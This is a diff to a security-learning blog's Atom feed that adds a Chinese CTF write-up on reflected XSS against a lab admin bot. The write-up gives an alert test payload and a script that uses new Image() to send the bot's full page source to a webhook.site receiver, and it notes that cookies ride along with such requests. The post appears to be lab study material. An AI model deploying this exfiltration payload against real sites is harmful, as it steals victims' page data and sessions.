@@ -10,7 +10,31 @@
   <rights>All rights reserved 2026, Crow.</rights>
   <subtitle>Crow. 的网络安全学习记录，记录 CTF、Web 安全与从 0 到 1 的成长过程。</subtitle>
   <title>Crow.</title>
-  <updated>2026-11-18T05:23:44.298Z</updated>
+  <updated>2026-11-26T11:02:25.708Z</updated>
+  <entry>
+    <author>
+      <name>Crow.</name>
+    </author>
+    <category term="XSS" scheme="https://lzzy-rz.github.io/Crow.github.io/categories/XSS/"/>
+    <category term="XSS" scheme="https://lzzy-rz.github.io/Crow.github.io/tags/XSS/"/>
+    <category term="CTF" scheme="https://lzzy-rz.github.io/Crow.github.io/tags/CTF/"/>
+    <category term="Web" scheme="https://lzzy-rz.github.io/Crow.github.io/tags/Web/"/>
+    <content>
+      <![CDATA[<p>工具:Webhook 接收器</p><p>环境:Ctfhub</p><p>内容:尝试XSS反射型</p><p>原理:构建一个带毒的URL,发给管理员(bot)去点击</p><h2 id="一-进入环境-看见两个输入框"><a href="#一-进入环境-看见两个输入框" class="headerlink" title="一,进入环境,看见两个输入框"></a>一,进入环境,看见两个输入框</h2><ul><li><strong>1,What’s your name</strong> (测试XSS注入点的地方)</li><li><strong>2,Send URL to Bot</strong> (为什么会有这个框?因为XSS漏洞是一种交互型的,单靠黑客是无法完成的,需用户或者管理员点开来完成整个hake链条,所以靶场给你配了一个机器人,来配合你完成)</li></ul><h2 id="二-Webhook接收器"><a href="#二-Webhook接收器" class="headerlink" title="二,Webhook接收器"></a>二,Webhook接收器</h2><p>这里使用”webhook.site”这个免费平台,它会给我们生成一个专属的随机URL(相当与一个信箱,当Bot访问了我们的恶意代码之后,代码会偷偷让Bot的浏览器向这个信箱发送HTTP请求,我们借此拿到数据.</p><h2 id="三-测试基本弹窗"><a href="#三-测试基本弹窗" class="headerlink" title="三,测试基本弹窗"></a>三,测试基本弹窗</h2><p>在第一个输入框输入<code>&lt;script&gt;alert(1)&lt;/script&gt;</code>.如果网页直接弹窗,说明没有基础防护.</p><h2 id="四-利用-new-Image-绕过并外带数据"><a href="#四-利用-new-Image-绕过并外带数据" class="headerlink" title="四,利用 new Image() 绕过并外带数据"></a>四,利用 <code>new Image()</code> 绕过并外带数据</h2><p>用 <code>new Image()</code> 构造请求, XSS 盲打中极其经典的隐蔽外带手法,能让 Bot 偷出数据且不被管理员察觉.</p><p>浏览器会认为这是一次加载图片的 GET 请求.浏览器发请求的时候,自动把目标站的 cookie 一起带上,不管这个请求是谁让它发的</p><h2 id="五-偷源码"><a href="#五-偷源码" class="headerlink" title="五,偷源码"></a>五,偷源码</h2><p>如果Bot 的 Cookie 设置了 HttpOnly 或者 Bot 环境本身没有 Cookie（本次靶场遇到了这种情况），我们可以尝试偷它的完整网页源码</p><figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-keyword">new</span> <span class="hljs-title class_">Image</span>().<span class="hljs-property">src</span>=<span class="hljs-string">&#x27;https://webhook.site/你的专属UUID?html=&#x27;</span>+<span class="hljs-built_in">encodeURIComponent</span>(<span class="hljs-variable language_">document</span>.<span class="hljs-property">documentElement</span>.<span class="hljs-property">outerHTML</span>)</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span><br></code></pre></td></tr></table></figure><p>原理:document.documentElement.outerHTML 可以获取包含 <code>&lt;html&gt;</code> 标签在内的完整页面代码。经过 encodeURIComponent 编码后，防止特殊字符截断 URL，强行发送出来</p><hr><p>⚠️ 声明：本文涉及的攻击技术仅供网络安全学习与授权测试（如CTF靶场）使用。严禁用于任何未授权的真实网络环境，否则将触犯法律！</p>]]>
+    </content>
+    <id>https://lzzy-rz.github.io/Crow.github.io/2026/11/26/XSS%E5%8F%8D%E5%B0%84%E5%9E%8B/</id>
+    <link href="https://lzzy-rz.github.io/Crow.github.io/2026/11/26/XSS%E5%8F%8D%E5%B0%84%E5%9E%8B/"/>
+    <published>2026-11-26T10:35:46.000Z</published>
+    <summary>
+      <![CDATA[<p>工具:Webhook 接收器</p>
+<p>环境:Ctfhub</p>
+<p>内容:尝试XSS反射型</p>
+<p>原理:构建一个带毒的URL,发给管理员(bot)去点击</p>
+<h2 id="一-进入环境-看见两个输入框"><a href="#一-进入环境-看见两个输入]]>
+    </summary>
+    <title>XSS反射型</title>
+    <updated>2026-11-26T11:02:25.708Z</updated>
+  </entry>
   <entry>
     <author>
       <name>Crow.</name>
